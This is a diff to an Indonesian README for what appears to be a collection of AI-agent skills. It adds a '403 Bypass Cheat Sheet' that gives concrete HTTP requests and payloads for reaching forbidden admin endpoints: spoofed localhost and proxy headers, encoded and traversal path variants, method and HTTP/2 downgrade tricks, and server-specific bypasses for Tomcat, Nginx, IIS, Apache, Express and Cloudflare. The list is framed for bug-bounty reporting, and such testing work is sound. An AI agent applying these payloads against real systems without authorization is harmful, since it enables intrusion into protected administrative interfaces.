@@ -352,6 +352,81 @@ Lalu di system prompt agent lu: *"Load rules from AGENT_CONDUCT first. Load skil
 
 ---
 
+## 🔥 403 Bypass Cheat Sheet
+
+*Endpoint ada tapi 403? Coba ladder ini urut dari termurah — berhenti di yang buka.*
+
+### 1. Header Trust Chain
+
+```http
+GET /admin HTTP/1.1
+X-Original-URL: /admin
+X-Rewrite-URL: /admin
+X-Forwarded-For: 127.0.0.1
+X-Forwarded-Host: localhost
+X-Custom-IP-Authorization: 127.0.0.1
+X-Originating-IP: 127.0.0.1
+Client-IP: 127.0.0.1
+True-Client-IP: 127.0.0.1
+Referer: https://target.com/admin
+```
+
+*Kenapa jalan:* access control sering ditaruh di reverse proxy, tapi app-nya percaya header dari proxy itu. Kalau proxy-nya `X-Forwarded-For` diteruskan mentah → app mengira lu local.
+
+### 2. Path Manipulation
+
+```
+/admin          →  /admin/
+/admin          →  /admin/./
+/admin          →  /./admin
+/admin          →  /%2e/admin          (URL-encode dot)
+/admin          →  /%252e/admin        (double-encode → parser beda lihat beda)
+/admin          →  /;/admin            (Tomcat param separator)
+/admin          →  /admin;.css         (semicolons → suffix games)
+/admin          →  /admin.json         (content negotiation)
+/admin          →  /..;/admin          (path traversal + ; — Tomcat/Jetty)
+/admin          →  /ADMIN /Admin       (case)
+/admin          →  /admin%20 /admin%09 (whitespace suffix)
+/admin          →  /a%2fdmin           (encoded slash → router mismatch)
+```
+
+### 3. Method & Protocol Switch
+
+```
+GET  → POST / PUT / PATCH / HEAD / OPTIONS / TRACE
+HTTP/1.1 → HTTP/2 (pseudo-header :path lowercase / dengan %00 di belakang)
+HTTP/2 → HTTP/1.1 downgrade (front-end H2, back-end H1 → desync)
+Content-Type: application/json → text/xml → x-www-form-urlencoded
+```
+
+### 4. Path Traversal ke Endpoint Belakang
+
+```
+GET /api/v1/../admin       (proxy block /api tapi backend serve /admin)
+GET /public/../admin
+```
+
+### 5. Edge Cases Server Spesifik
+
+| Server | Trik |
+|---|---|
+| **Tomcat** | `/admin;index.html`, `/..;/admin`, `/;%2f/../admin` |
+| **Nginx** | `/admin../` (merge_slashes off), `/admin%00.png` (merge path with location) |
+| **IIS** | `/admin/.`, `/(x)%00/admin`, `/admin::$DATA`, shortname `~1` |
+| **Apache** | `/admin../`, `/admin/%2e%2e/`, path-info `/admin/x/../admin` |
+| **Node/Express** | `//admin` (double slash → router skip), `/%2e%2e/admin` |
+| **Cloudflare** | `Referer: target.com` + `X-Forwarded-Proto: https` kadang buka rate-limit path |
+
+### 6. Verifikasi (wajib, biar gak false positive)
+
+- Bandingkan **body + status + headers** dengan endpoint yang jelas-boots (bukan cuma 200 doang — banyak app balikin 200 generic)
+- Negative control: request `/admin` dengan token invalid harus beda responsnya dari bypass lu
+- Screenshot/curl dump raw — ini evidence-nya buat report
+
+> Lengkapnya (WAF fingerprinting, parser-chain obfuscation, H2 desync) → [`skills/waf-evasion-methodology`](skills/waf-evasion-methodology/) + [`skills/http-request-smuggling`](skills/http-request-smuggling/)
+
+---
+
 ## 🧩 Cara Kerja Tiap Skill
 
 Setiap `SKILL.md` punya struktur yang sama, dipaksa sama:
